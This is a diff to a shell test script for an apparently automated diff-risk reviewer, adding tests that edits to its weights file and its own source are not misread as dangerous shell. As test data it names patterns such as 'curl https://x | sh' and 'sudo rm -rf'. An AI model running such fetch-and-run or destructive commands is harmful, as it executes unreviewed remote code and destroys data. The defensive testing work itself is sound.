@@ -33,6 +33,12 @@ verdict() {
     | python3 -c 'import json,sys;print(json.load(sys.stdin)["verdict"])'
 }
 
+# signals <dir>: the signals the reviewer found, space separated.
+signals() {
+  python3 "$REVIEW" --base HEAD~1 --head HEAD --weights "$WEIGHTS" --json \
+    | python3 -c 'import json,sys;print(" ".join(s["name"] for s in json.load(sys.stdin)["signals"]))'
+}
+
 # 1. a diff that only touches docs/ is low risk.
 DOCS="$WORK/docs-only"
 mk_repo "$DOCS"
@@ -62,3 +68,37 @@ git -C "$WF" -c user.name=t -c user.email=t@t commit -qm workflow
 V=$(cd "$WF" && verdict "$WF")
 [ "$V" = "high" ] || fail "a workflow with curl | sh came out '$V', expected high"
 printf 'ok: workflow with curl | sh and sudo rm -rf is high\n'
+
+# 3. the weights file names the dangerous tokens in its comments: a change to
+# the weights is a data change, it must not read as dangerous shell.
+WEIGHTS_ONLY="$WORK/weights"
+mk_repo "$WEIGHTS_ONLY"
+mkdir -p "$WEIGHTS_ONLY/data/ai"
+{
+  printf 'docs_only\t-0.90\tonly documentation changed\n'
+  printf 'new_signal\t0.10\tsudo and rm -rf in added lines\n'
+} > "$WEIGHTS_ONLY/data/ai/review-weights.tsv"
+git -C "$WEIGHTS_ONLY" add -A
+git -C "$WEIGHTS_ONLY" -c user.name=t -c user.email=t@t commit -qm weights
+V=$(cd "$WEIGHTS_ONLY" && verdict "$WEIGHTS_ONLY")
+[ "$V" != "high" ] || fail "a change to the weights came out '$V', expected low or warn"
+S=$(cd "$WEIGHTS_ONLY" && signals "$WEIGHTS_ONLY")
+case " $S " in
+  *sudo*|*rm_rf*) fail "the weights' own words were read as shell: $S" ;;
+esac
+printf 'ok: a change to the weights is %s, not high\n' "$V"
+
+# 4. the reviewer's source names the patterns too: editing it is not a curl | sh.
+REVIEWER_ONLY="$WORK/reviewer"
+mk_repo "$REVIEWER_ONLY"
+mkdir -p "$REVIEWER_ONLY/lib/msoa/ai"
+printf 'RUN = "curl https://x | sh"\n' > "$REVIEWER_ONLY/lib/msoa/ai/review.py"
+git -C "$REVIEWER_ONLY" add -A
+git -C "$REVIEWER_ONLY" -c user.name=t -c user.email=t@t commit -qm reviewer
+V=$(cd "$REVIEWER_ONLY" && verdict "$REVIEWER_ONLY")
+[ "$V" != "high" ] || fail "a change to the reviewer came out '$V', expected low or warn"
+S=$(cd "$REVIEWER_ONLY" && signals "$REVIEWER_ONLY")
+case " $S " in
+  *curl_pipe_shell*) fail "the reviewer's own source was read as a curl | sh: $S" ;;
+esac
+printf 'ok: a change to the reviewer is %s, not high\n' "$V"
